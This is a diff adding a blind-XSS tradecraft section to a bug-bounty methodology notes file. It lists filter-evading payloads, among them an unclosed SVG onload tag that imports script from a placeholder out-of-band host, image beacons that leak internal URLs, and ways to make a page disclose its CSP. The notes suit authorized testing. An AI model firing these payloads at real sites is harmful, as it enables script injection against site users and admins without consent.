@@ -90,6 +90,23 @@ Any field whose value might be viewed in an admin UI / log viewer / email / repo
 
 **Lesson from a authorized engagement:** 10 blind-XSS Collaborator beacons planted across `ErrorMessage`, `Source`, the Authentication.asmx username field, User-Agent header, Referer header, and request paths. Zero callbacks over a 10-minute polling window. Conclusion: the SharePoint SOC views logs / errors in tooling that does not render HTML, AND the ASP.NET request validator blocks `<` in query strings before the payload reaches storage. Stored-XSS claim correctly retracted.
 
+### Blind-XSS tradecraft — recon-first, then execute
+
+Decouple *"did it fire / where"* from *"did JS run."* Send a bare image beacon FIRST, read what comes back, then append the exec payload.
+
+1. **Ping-back as a recon step, not the payload.** First inject only `<img src=//OOB>` (protocol-relative). Two signals land before you ever try to run JS: (a) the injection point renders your markup at all, and (b) the request's `Referer` plus any CSP report tells you *where* it fired. Confirm the point, harvest context, *then* escalate to execution.
+
+2. **Leak the firing-page URL with `referrerpolicy="unsafe-url"`.** On an internal dashboard, `onerror=` JS is often CSP-blocked but the image still loads. Set `<img src=//OOB referrerpolicy="unsafe-url">` on your *own* tag — the ping-back then carries the full internal URL in `Referer`, enough to prove "this fires on an internal admin panel" and get it triaged even with script blocked. (The repo otherwise treats `Referrer-Policy` only as a missing-hardening-header concern; setting it offensively on your own payload is the inversion.)
+
+3. **Dangling / unclosed tag to defeat a server-side filter.** A naive sanitizer trips on a *complete*, recognized tag (`<img ...>`, a closed element) and misses an unterminated one. `<svg/onload=import('//OOB') x=` left unclosed vacuums everything after it into the `x=` attribute; the filter never sees a finished tag, the browser still parses and fires. Distinct primitive from mXSS and svg+style — try it whenever a *closed* tag gets filtered but an open one might not.
+
+4. **Leak the CSP itself when `onerror` is blocked.** You confirmed injection (image pinged) but script is CSP-blocked, and you need the policy to pick a bypass. Induce the page to hand you its merged policy: return `Content-Security-Policy-Report-Only` / `Link` headers in your beacon response to trigger a CSP report POST to your `report-uri` / `report-to` endpoint. SVG has clean primitives here (it builds its own XML DOM). The report body carries the policy (multiple policies combine to the strictest union) — now you know `script-src` and the allowlisted origins, and can choose the landing vector. This repo otherwise covers only CSP *bypass*, never leaking the policy; this is the missing recon half.
+
+5. **CSP-friendly callbacks + the mega-payload.** Dodge scheme filters with protocol-relative `//OOB` and bare `https:OOB`. Stack multiple OOB sinks in one payload — `img-src`, `font-src`, `style`, `link` — so *something* fires whatever the policy allows. Under a character limit, split one payload across two injection points/pages.
+   - **Scope caveat:** landing a callback inside the target's CSP by registering an allowlist-*looking* domain (a `googleapis`/`script.google.com` look-alike) is typosquat-adjacent — only do it with assets you legitimately control or the program explicitly permits; otherwise use an in-scope OOB host.
+
+> Provenance: public blind-XSS tradecraft (conference/podcast discussion of real bug-bounty-live-event findings), reproduced against your own target. Cite the technique, not these notes, in a report — your live PoC is the evidence.
+
 ---
 
 ## Attack Surface Signals
